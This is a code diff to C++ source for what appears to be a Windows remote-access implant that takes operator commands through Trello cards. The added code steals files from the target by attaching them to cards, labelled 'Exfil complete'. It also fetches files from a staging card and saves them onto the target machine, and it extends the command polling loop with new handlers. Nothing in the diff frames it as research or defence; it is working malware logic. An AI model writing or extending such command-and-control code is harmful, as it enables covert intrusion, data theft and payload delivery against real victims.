@@ -58,11 +58,11 @@ static std::string PostSystemConfig(const std::string& sysName,
     return "";
 }
 
-static void HandleUpload(const std::string& filePath, const std::string& resListId) {
-    std::string command = "upload " + filePath;
+static void HandleDownload(const std::string& filePath, const std::string& resListId) {
+    std::string command = "download " + filePath;
     std::string cardId = CreateTrelloCard(resListId, command);
     if (cardId.empty()) {
-        PostResults(command, "Failed to create result card for upload.", resListId);
+        PostResults(command, "Failed to create result card for download.", resListId);
         return;
     }
 
@@ -74,8 +74,43 @@ static void HandleUpload(const std::string& filePath, const std::string& resList
         return;
     }
 
-    std::cout << "[+] Upload complete. Card ID: " << cardId
+    std::cout << "[+] Exfil complete. Card ID: " << cardId
               << " First attachment: " << attachUrl << std::endl;
+}
+
+static void HandleUpload(const std::string& stagingCardId, const std::string& resListId) {
+    std::string command = "upload " + stagingCardId;
+    std::string trimmedId = stagingCardId;
+    size_t first = trimmedId.find_first_not_of(" \t\r\n");
+    size_t last = trimmedId.find_last_not_of(" \t\r\n");
+    if (first == std::string::npos) {
+        PostResults(command, "Empty staging card id.", resListId);
+        return;
+    }
+    trimmedId = trimmedId.substr(first, last - first + 1);
+
+    std::string originalName;
+    if (!GetManifestOriginalName(trimmedId, originalName)) {
+        PostResults(command, "Failed to read file manifest from staging card.", resListId);
+        return;
+    }
+
+    char cwd[MAX_PATH];
+    DWORD cwdLen = GetCurrentDirectoryA(MAX_PATH, cwd);
+    if (cwdLen == 0 || cwdLen >= MAX_PATH) {
+        PostResults(command, "Failed to get current working directory.", resListId);
+        return;
+    }
+
+    std::string localPath = std::string(cwd) + "\\" + originalName;
+    std::string error;
+    if (!DownloadCardFile(trimmedId, localPath, error)) {
+        PostResults(command, "Download to target failed: " + error, resListId);
+        return;
+    }
+
+    PostResults(command, "Saved: " + localPath, resListId);
+    std::cout << "[+] Inbound file saved: " << localPath << std::endl;
 }
 
 static void CommandPollingLoop(const std::string& cmdListId, const std::string& resListId) {
@@ -123,6 +158,10 @@ static void CommandPollingLoop(const std::string& cmdListId, const std::string& 
                 } else {
                     PostResults("!session_stop", "No active session.", resListId);
                 }
+                DeleteCommandCard(cmdId);
+            }
+            else if (command.rfind("download ", 0) == 0) {
+                HandleDownload(command.substr(9), resListId);
                 DeleteCommandCard(cmdId);
             }
             else if (command.rfind("upload ", 0) == 0) {
